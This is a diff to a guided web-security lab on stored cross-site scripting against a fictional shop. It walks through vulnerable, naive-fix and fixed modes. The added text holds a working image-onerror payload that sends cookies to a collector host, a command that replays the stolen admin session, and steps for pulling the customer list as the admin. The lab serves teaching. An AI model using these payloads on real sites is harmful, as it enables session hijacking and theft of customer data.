@@ -16,6 +16,8 @@ guide-6-field: message
 guide-6-submit: default
 guide-9-field: message
 guide-9-submit: default
+guide-12-field: message
+guide-12-submit: default
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
 source: shop/src/variants/xss-cookie-theft
 ---
@@ -57,16 +59,17 @@ The admin saw a message with a broken image and nothing else. The collector saw 
 tail -n 3 ~/collector.log
 ```
 
-Take the session token from the log:
+Hand the session token from the log to the attacker's page:
 
 ```attacker-terminal
-sid=$(grep -o 'nordvik_session=[0-9a-f]*' ~/collector.log | tail -1 | cut -d= -f2); echo "$sid"
+grep -o 'nordvik_session=[0-9a-f]*' ~/collector.log | tail -1 | /opt/tools/use-cookie.py xss-cookie-theft/vulnerable
 ```
 
-And send it as your own cookie. The back office greets you as the admin:
+The Victim pane is now the attacker's own browser. Open the page: it sets the stolen cookie and the
+shop's back office greets you as the admin, with no password.
 
-```attacker-terminal
-curl -s -b "nordvik_session=$sid" http://shop:3000/v/xss-cookie-theft/vulnerable/admin | grep -o 'Welcome back, [^<]*'
+```attacker-web
+phish/use-cookie-xss-cookie-theft
 ```
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`). The naive fix marks the session cookie `HttpOnly`,
@@ -85,7 +88,8 @@ tail -n 3 ~/collector.log
 ```
 
 The request still arrives, so the script still ran, but it ends in an empty `c?`: there was no cookie to
-read. The attacker does not need it. The script runs in the admin's page, so every request it makes
+read, and the session stolen in the first part is no use here (each mode has its own sessions). The
+attacker does not need the cookie. The script runs in the admin's page, so every request it makes
 carries the admin's cookie anyway. This message reads the back office's Customers page **as the admin**
 and sends every email address on it to the collector:
 
@@ -103,11 +107,24 @@ tail -n 3 ~/collector.log
 
 One line in the log is a `POST /c` with the customer list: `admin@nordvik.example erik.lund@nordvik.example …`.
 
-**3. Fixed.** Switch to *Fixed* (press `3`) and repeat both messages. The Send and Run buttons above act
-in the mode you are in now. Sign in as `admin` (password `nordvik-admin-demo-only`) in the Victim pane
-and open the Support inbox: the messages, including the ones posted in the other modes, show as
-text. Run the admin again: nothing new reaches the collector. Reset the shop to remove the posted
-messages.
+**3. Fixed.** Switch to *Fixed* (press `3`). The Send and Run buttons act in the mode you are in now.
+Post the first message again and have the admin read it:
+
+```victim
+<img src=x onerror="new Image().src='//{{collector}}/c?'+document.cookie">
+```
+
+```victim-bot
+admin-reads-support
+```
+
+```attacker-terminal
+tail -n 3 ~/collector.log
+```
+
+Nothing new reaches the collector: the last lines are the old ones. To see why, sign in as `admin`
+(password `nordvik-admin-demo-only`) in the Victim pane and open the Support inbox: the messages,
+including the ones posted in the other modes, show as text. Reset the shop to remove them.
 
 ## Why
 
